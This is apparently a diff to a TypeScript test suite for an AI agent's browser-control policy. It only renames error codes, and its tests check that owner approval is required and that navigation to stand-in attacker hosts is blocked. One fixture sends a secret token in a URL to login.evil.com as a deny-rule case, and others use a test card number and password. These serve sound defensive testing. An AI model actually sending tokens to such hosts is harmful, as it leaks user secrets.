@@ -212,7 +212,7 @@ describe("computer policy enforcement (host side)", () => {
       .run({ action: "navigate", url: "https://login.evil.com/x?token=SECRET" })
       .catch((e) => e as BotsComputerError);
     expect(error).toBeInstanceOf(BotsComputerError);
-    expect((error as BotsComputerError).code).toBe("SONG_COMPUTER_POLICY_DENIED");
+    expect((error as BotsComputerError).code).toBe("BOT_COMPUTER_POLICY_DENIED");
     expect((error as BotsComputerError).detail).toEqual({
       kind: "navigate",
       phase: "request",
@@ -229,7 +229,7 @@ describe("computer policy enforcement (host side)", () => {
       agentId: "agent",
       kind: "navigate",
       phase: "request",
-      code: "SONG_COMPUTER_POLICY_DENIED",
+      code: "BOT_COMPUTER_POLICY_DENIED",
       host: "login.evil.com",
       ruleIndex: 0,
     });
@@ -259,7 +259,7 @@ describe("computer policy enforcement (host side)", () => {
     expect(await f.code(f.run({ action: "navigate", url: "https://docs.good.com/" }))).toBe("ok");
     // A default-effect refusal is answered from the chat (ADR-0250), not a hard refusal.
     expect(await f.code(f.run({ action: "navigate", url: "https://good.com/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
   });
 
@@ -272,15 +272,15 @@ describe("computer policy enforcement (host side)", () => {
     const error = await f
       .run({ action: "navigate", url: "https://good.com/redirector" })
       .catch((e) => e as BotsComputerError);
-    expect((error as BotsComputerError).code).toBe("SONG_COMPUTER_EGRESS_BLOCKED");
+    expect((error as BotsComputerError).code).toBe("BOT_COMPUTER_EGRESS_BLOCKED");
     expect((error as BotsComputerError).detail).toMatchObject({
       phase: "result",
       host: "evil.com",
     });
-    expect(f.events[0]).toMatchObject({ phase: "result", code: "SONG_COMPUTER_EGRESS_BLOCKED" });
+    expect(f.events[0]).toMatchObject({ phase: "result", code: "BOT_COMPUTER_EGRESS_BLOCKED" });
     // The next observation of that page is refused too: it is inert until the agent leaves it.
-    expect(await f.code(f.run({ action: "snapshot" }))).toBe("SONG_COMPUTER_EGRESS_BLOCKED");
-    expect(await f.code(f.run({ action: "screenshot" }))).toBe("SONG_COMPUTER_EGRESS_BLOCKED");
+    expect(await f.code(f.run({ action: "snapshot" }))).toBe("BOT_COMPUTER_EGRESS_BLOCKED");
+    expect(await f.code(f.run({ action: "screenshot" }))).toBe("BOT_COMPUTER_EGRESS_BLOCKED");
     // Leaving it is still allowed.
     f.redirect(null);
     expect(await f.code(f.run({ action: "navigate", url: "https://good.com/" }))).toBe("ok");
@@ -296,7 +296,7 @@ describe("computer policy enforcement (host side)", () => {
     const id = await f.snapshotId();
     f.clickLands("https://evil.com/");
     expect(await f.code(f.run({ action: "click", snapshotId: id, ref: "@e1" }))).toBe(
-      "SONG_COMPUTER_EGRESS_BLOCKED",
+      "BOT_COMPUTER_EGRESS_BLOCKED",
     );
   });
 
@@ -306,12 +306,12 @@ describe("computer policy enforcement (host side)", () => {
     );
     await f.grant();
     f.setTab("https://evil.com/");
-    expect(await f.code(f.run({ action: "snapshot" }))).toBe("SONG_COMPUTER_EGRESS_BLOCKED");
+    expect(await f.code(f.run({ action: "snapshot" }))).toBe("BOT_COMPUTER_EGRESS_BLOCKED");
     expect(
       await f.code(
         f.run({ action: "scroll", snapshotId: "00000000-0000-4000-8000-000000000000", deltaY: 1 }),
       ),
-    ).toBe("SONG_COMPUTER_EGRESS_BLOCKED");
+    ).toBe("BOT_COMPUTER_EGRESS_BLOCKED");
   });
 
   it("applies interact rules to click/type/key on the current page's host", async () => {
@@ -322,7 +322,7 @@ describe("computer policy enforcement (host side)", () => {
     await f.run({ action: "navigate", url: "https://forms.example.com/" });
     const id = await f.snapshotId();
     expect(await f.code(f.run({ action: "type", snapshotId: id, ref: "@e1", text: "hi" }))).toBe(
-      "SONG_COMPUTER_POLICY_DENIED",
+      "BOT_COMPUTER_POLICY_DENIED",
     );
     // Reading the same page is not interaction.
     expect(await f.code(f.run({ action: "snapshot" }))).toBe("ok");
@@ -367,7 +367,7 @@ describe("computer policy enforcement (host side)", () => {
       },
     });
     expect(await f.code(broken.action(f.agent, target, { action: "snapshot" }))).toBe(
-      "SONG_COMPUTER_POLICY_UNAVAILABLE",
+      "BOT_COMPUTER_POLICY_UNAVAILABLE",
     );
   });
 });
@@ -382,7 +382,7 @@ describe("computer dry run", () => {
     const error = (await f
       .run({ action: "navigate", url: "https://shop.example.com/cart?card=4111" })
       .catch((e) => e)) as BotsComputerError;
-    expect(error.code).toBe("SONG_COMPUTER_APPROVAL_REQUIRED");
+    expect(error.code).toBe("BOT_COMPUTER_APPROVAL_REQUIRED");
     expect(error.detail).toMatchObject({
       status: "awaiting_owner_approval",
       planned: { kind: "navigate", host: "shop.example.com", detail: "Open a page" },
@@ -404,7 +404,7 @@ describe("computer dry run", () => {
     expect(ok.result.command).toBe("navigate");
     expect(
       await f.code(f.run({ action: "navigate", url: "https://shop.example.com/cart?card=4111" })),
-    ).toBe("SONG_COMPUTER_APPROVAL_REQUIRED");
+    ).toBe("BOT_COMPUTER_APPROVAL_REQUIRED");
   });
 
   it("an approval covers only the exact action", async () => {
@@ -414,7 +414,7 @@ describe("computer dry run", () => {
     const [row] = await f.ownerApprovals.listPending();
     await f.ownerApprovals.decide(row!.id, "approve");
     expect(await f.code(f.run({ action: "navigate", url: "https://b.example.com/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
   });
 
@@ -425,7 +425,7 @@ describe("computer dry run", () => {
     const [row] = await f.ownerApprovals.listPending();
     await f.ownerApprovals.decide(row!.id, "decline");
     expect(await f.code(f.run({ action: "navigate", url: "https://a.example.com/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
     expect(f.getTab()).toBe("about:blank");
   });
@@ -438,7 +438,7 @@ describe("computer dry run", () => {
     const error = (await f
       .run({ action: "type", snapshotId: id, ref: "@e1", text: "hunter2-password" })
       .catch((e) => e)) as BotsComputerError;
-    expect(error.code).toBe("SONG_COMPUTER_APPROVAL_REQUIRED");
+    expect(error.code).toBe("BOT_COMPUTER_APPROVAL_REQUIRED");
     expect(error.detail).toMatchObject({
       planned: {
         kind: "interact",
@@ -465,7 +465,7 @@ describe("computer dry run", () => {
     );
     await f.grant();
     expect(await f.code(f.run({ action: "navigate", url: "https://evil.com/" }))).toBe(
-      "SONG_COMPUTER_POLICY_DENIED",
+      "BOT_COMPUTER_POLICY_DENIED",
     );
     expect(await f.ownerApprovals.listPending()).toEqual([]);
   });
@@ -540,11 +540,11 @@ describe("BASIC computer policy and the site approval card (ADR-0250)", () => {
     await f.grant();
     f.sent.length = 0;
     const error = (await f.run({ action: "navigate", url }).catch((e) => e)) as BotsComputerError;
-    expect(error.code).toBe("SONG_COMPUTER_APPROVAL_REQUIRED");
+    expect(error.code).toBe("BOT_COMPUTER_APPROVAL_REQUIRED");
     expect(error.detail).toMatchObject({ status: "awaiting_owner_approval" });
     expect(f.sent).not.toContain("navigate");
     expect(await sites(f)).toHaveLength(1);
-    expect(f.events[0]).toMatchObject({ code: "SONG_COMPUTER_POLICY_DENIED", reason: "default" });
+    expect(f.events[0]).toMatchObject({ code: "BOT_COMPUTER_POLICY_DENIED", reason: "default" });
   });
 
   it("an approved card allows one LAN site, and nothing else", async () => {
@@ -561,10 +561,10 @@ describe("BASIC computer policy and the site approval card (ADR-0250)", () => {
     const snapshotId = await f.snapshotId();
     expect(await f.code(f.run({ action: "click", snapshotId, ref: "@e1" }))).toBe("ok");
     expect(await f.code(f.run({ action: "navigate", url: "http://192.168.1.21/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
     expect(await f.code(f.run({ action: "navigate", url: "http://192.168.1.20:8080/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
   });
 
@@ -594,7 +594,7 @@ describe("BASIC computer policy and the site approval card (ADR-0250)", () => {
     const [row] = await sites(f);
     expect(await f.ownerApprovals.decide(row!.id, "decline")).toBe("declined");
     expect(await f.code(f.run({ action: "navigate", url: "http://nas/" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
     expect(f.sent).not.toContain("navigate");
   });
@@ -643,7 +643,7 @@ describe("BASIC computer policy and the site approval card (ADR-0250)", () => {
     );
     await f.grant();
     expect(await f.code(f.run({ action: "navigate", url: "http://10.0.0.5/" }))).toBe(
-      "SONG_COMPUTER_POLICY_DENIED",
+      "BOT_COMPUTER_POLICY_DENIED",
     );
     expect(await sites(f)).toEqual([]);
   });
@@ -679,7 +679,7 @@ describe("BASIC computer policy and the site approval card (ADR-0250)", () => {
         { ownerAllowed: () => false },
         { action: "decide", approvalId: listed.approvals[0]!.id, decision: "approve" },
       ),
-    ).rejects.toThrow("SONG_OWNER_APPROVAL_DENIED");
+    ).rejects.toThrow("BOT_OWNER_APPROVAL_DENIED");
     expect(f.host.port.waived?.("agent", "nas:80")).toBe(false);
     expect(await sites(f)).toHaveLength(1);
   });
@@ -700,7 +700,7 @@ describe("always-ask kinds and the credential hand-off (ADR-0160)", () => {
     const error = (await f
       .run({ action: "click", snapshotId, ref: "@e1" })
       .catch((e) => e)) as BotsComputerError;
-    expect(error.code).toBe("SONG_COMPUTER_APPROVAL_REQUIRED");
+    expect(error.code).toBe("BOT_COMPUTER_APPROVAL_REQUIRED");
     expect(error.detail).toMatchObject({
       status: "awaiting_owner_approval",
       actionKind: "delete",
@@ -786,7 +786,7 @@ describe("always-ask kinds and the credential hand-off (ADR-0160)", () => {
     f.setTab("http://192.168.1.20/");
     const first = await f.snapshotId();
     expect(await f.code(f.run({ action: "click", snapshotId: first, ref: "@e1" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
     const [row] = await f.ownerApprovals.listPending();
     expect(await f.ownerApprovals.decide(row!.id, "approve", "conversation")).toBe("approved");
@@ -827,7 +827,7 @@ describe("always-ask kinds and the credential hand-off (ADR-0160)", () => {
     f.setTab("https://example.com/");
     const snapshotId = await f.snapshotId();
     expect(await f.code(f.run({ action: "click", snapshotId, ref: "@e1" }))).toBe(
-      "SONG_COMPUTER_APPROVAL_REQUIRED",
+      "BOT_COMPUTER_APPROVAL_REQUIRED",
     );
   });
 });
